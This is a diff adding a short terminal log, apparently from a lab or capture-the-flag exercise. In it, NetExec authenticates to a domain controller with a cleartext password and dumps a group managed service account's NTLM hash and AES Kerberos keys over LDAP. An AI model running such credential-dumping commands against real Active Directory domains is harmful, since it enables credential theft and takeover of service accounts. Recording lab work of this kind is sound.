@@ -1,0 +1,11 @@
+$ nxc smb 10.1.239.67 -u pebble -p "PebbleIs47!"
+SMB                      10.1.239.67     445    DC01             [*] Windows 11 / Server 2025 Build 26100 x64 (name:DC01) (domain:kitsune.local) (signing:True) (SMBv1:False) (Null Auth:True) (DC:True)
+SMB                      10.1.239.67     445    DC01             [+] kitsune.local\pebble:PebbleIs47! 
+
+$ nxc ldap 10.1.239.67 -u pebble -p "PebbleIs47!" --gmsa
+LDAP                     10.1.239.67     389    DC01             [*] Windows 11 / Server 2025 Build 26100 (name:DC01) (domain:kitsune.local) (signing:Enforced) (channel binding:Never) 
+LDAP                     10.1.239.67     389    DC01             [+] kitsune.local\pebble:PebbleIs47! 
+LDAP                     10.1.239.67     389    DC01             [*] Getting GMSA Passwords
+LDAP                     10.1.239.67     389    DC01             Account: svc_gmsa$            NTLM: b8696283f6628ac0ccee1434a519ba06     PrincipalsAllowedToReadPassword: IT
+LDAP                     10.1.239.67     389    DC01             Account: svc_gmsa$            aes128-cts-hmac-sha1-96: 1f47614205171838c62e26c9392d63da
+LDAP                     10.1.239.67     389    DC01             Account: svc_gmsa$            aes256-cts-hmac-sha1-96: 2a08d7cafe01f198a086f279d2987c0202cd6f10be1de6d3a70027b1d2d871ca
